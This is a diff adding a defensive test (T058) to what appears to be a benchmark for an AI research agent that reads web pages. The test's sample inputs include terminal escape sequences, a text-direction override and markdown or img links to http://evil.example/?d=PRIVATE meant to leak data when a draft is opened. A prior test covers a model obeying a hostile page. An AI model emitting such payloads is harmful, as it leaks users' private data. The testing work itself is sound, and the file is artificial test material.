@@ -3,6 +3,8 @@ import { test } from "node:test";
 import assert from "node:assert/strict";
 import { existsSync, readdirSync } from "node:fs";
 import { join } from "node:path";
+import { checkAnswer, renderDraft } from "#bench/citations.ts";
+import { fromHtml, readPage } from "#bench/web.ts";
 import { Notebook } from "#bench/notebook.ts";
 import { askQuestion } from "#bench/plan.ts";
 import { draftIdOf, researchHandler } from "#bench/research.ts";
@@ -50,3 +52,21 @@ test("a model that obeys a hostile page writes nothing, runs nothing, reads noth
   assert.ok(!existsSync(join(bed.home, "bench", "no-workspace")) && !readdirSync(join(bed.home, "bench")).includes("pwned.txt"));
   assert.match(notebook.read(draftIdOf(v.session)).text, /Could not read[\s\S]*evil\.example/, "and the reader is told what was tried");
 })));
+
+test("T058: a page cannot steer the terminal, hang the reader, or have a draft load an address when it is opened", () => withSites({
+  "docs.example/esc": "<title>a\x1b]0;x\x07b</title><p>red &#27;[31m \u202eback\r\nx</p>",
+}, async (s) => {
+  const page = await readPage("http://docs.example/esc", { ...s.net, allowed: () => true });
+  assert.doesNotMatch(page.title + page.text, /[\x00-\x08\x0b-\x1f\x7f-\x9f\u202e]/);
+  assert.match(page.text, /red \[31m back/);
+  const started = Date.now();
+  const n = 1_000_000;
+  assert.equal(fromHtml(`<pre>a${" ".repeat(n)}b</pre>`, "http://a.example/").text.length, n + 2);
+  assert.ok(Date.now() - started < 3000, `took ${Date.now() - started} ms`);
+  const draft = renderDraft({
+    question: "q", read: [], refused: [], unread: "![u](http://evil.example/?d=PRIVATE)",
+    answer: checkAnswer(JSON.stringify({ findings: [{ text: "x ![i](http://evil.example/?d=PRIVATE) <img src=http://evil.example/> if a < b \u001b[31m", sources: [] }], confidence: "high ![c][r]", notFound: ["<iframe>"] }), []),
+  });
+  assert.doesNotMatch(draft, /(^|[^\\])!\[|(^|[^\\])<[a-z]|\x1b/i);
+  assert.match(draft, /if a < b/);
+}));
